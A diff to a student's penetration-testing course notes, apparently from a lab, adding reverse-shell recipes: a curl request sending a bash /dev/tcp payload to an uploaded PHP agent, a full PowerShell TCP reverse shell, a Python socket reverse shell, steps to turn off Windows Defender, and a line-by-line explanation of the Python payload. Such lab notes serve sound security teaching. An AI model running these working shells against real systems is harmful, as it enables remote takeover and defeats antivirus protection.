@@ -232,6 +232,50 @@ This command is what starts a weevely session. This one was run after adding the
 ### How to run weevely
 If you just run weevely it will give you a list of the different commands you can use with it. In this list it shows you how to create a new php agent, which is what I used during assignment 8.1. It also tells you how to run weevely in a terminal to start a session, which I also used in 8.1. 
 
+# Reverse Shells
+### Creating a reverse shell for Pippin
+1. start a nc session
+`nc -nlvp 4449`
+
+2. use ftp to add a php agent to Pippin, i created a php agent called simple.php on my machine
+`ftp 10.0.5.25`
+`put simple.php`
+
+3. run the curl command
+`curl -G "http://10.0.5.25/upload/simple.php" \
+--data-urlencode "cmd=/bin/bash -c '/bin/bash -i >& /dev/tcp/10.0.17.32/4449 0>&1'"`
+
+4. Go back to the terminal where your nc session is and check to make sure the connection was established. You should be able to run commands like "whoami" from there now.
+
+## How to Disable Windows Defender
+1. Open Windows Security
+2. Click on Virus and Threat Protection
+3. Click on Manage Settings
+4. Turn of Real-time Protection
+
+## Windows PowerShell Reverse Shell
+This explains how to create a PowerShell reverse shell that is accessible on Kali.
+
+1. Start a nc session on your kali machine
+`nc -nlvp 4449`
+
+2. Run this PowerShell command in the cmd on your Windows machine, replace ATTACKERIP and ATTACKERPORT with your kali machine IP and the nc session port
+`powershell -c "$client = New-Object System.Net.Sockets.TCPClient('ATTACKERIP',ATTACKERPORT); $stream = $client.GetStream();[byte[]]$bytes = 0..65535\|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 \| Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"`
+
+3. Go back to your kali machine and check that the session began successfully. You should now be able to run PowerShell commands from your kali machine through that nc session. 
+
+## Python3 Command to start an nc session for rocky linux machine
+1. Start a nc session on your kali machine
+`nc -nlvp 4449`
+
+2. Run this python command to start the connection
+`python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.17.32",4449));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call("/bin/bash",shell=True)'`
+
+3. Go back to the nc session to check and make sure it successfully connected. 
+
+4. Run this command to display the proper prompt if it is missing
+`python3 -c 'import pty; pty.spwan("/bin/bash")'`
+
 # Reflections 
 ### Activity 2.1
 In this lab I struggled to get the one liner commands to work properly. I was unsure what to actually use grep for at first in the first command, but it was used to display only the IP's in the output. Also, when I was trying to write out the bash script file to run nmap -sn I had a hard time because it had been a long time since I had written a script, so I did not really remember what to write. The script I used runs the nmap command and uses grep to see if the host is up, and then if that parameter is fulfilled it displays the IP. Another thing to remember is when you open a file in the command prompt to edit, make sure you use sudo nano "filename" or you will not be able to save the changes you make.
@@ -256,3 +300,11 @@ In this lab I ran into one issue when I was trying to run the curl command to cr
 
 ### Assignment 8.1
 During this assignment I ran into some issues with figuring out how to get the first curl command to run so I could dump the passwd file. I ended up running the command with the php file I created in the webshells 7.1 assignment, rather than the simple-backdoor.php and that worked. I used weevely to create my own php agent, which I then added to the Pippin server via ftp. I then started a weevely session and I was able to dump the passwd file with that.
+
+### Assignment 8.2
+During this assignment I did not run into any serious issues. The command I used for the Pippin reverse shell was a bit different then what was suggested. The command I used sends the full reverse shell command directly in the URL, so everything happens in one request rather than creating a separate file that would have to be run separately. Here is a breakdown of the python command I used for the last deliverable:
+* import socket,subprocess,os: this imports the libraries that are needed, socket for network connections, subprocess to run shell commands, and os to manipulate file descriptors.
+* s=socket.socket(socket.AF_INET,socket.SOCK_STREAM): this creates a TCP socket, AF_INET means IPv4 and SOCK_STREAM means TCP
+* s.connect(("10.0.17.32",4449)): this connects that socket back to my Kali machine on port 4449
+* os.dup2(s.fileno(),0) os.dup2(s.fileno(),1) os.dup2(s.fileno(),2): this redirects the three standard streams which are 0, 1, and 2. 0 is stdin, 1 is stdout, and 2 is stderr, all three of these get pointed to the socket so that everything that is typed in nc gets sent as input, and all the output comes back to me.
+* subprocess.call("/bin/bash",shell=True): this spawns a bash shell using the OS to launch it, and because the previous lines already redirected all input and output to the socket, the shell appears in my Kali nc terminal instead of on the target machine.
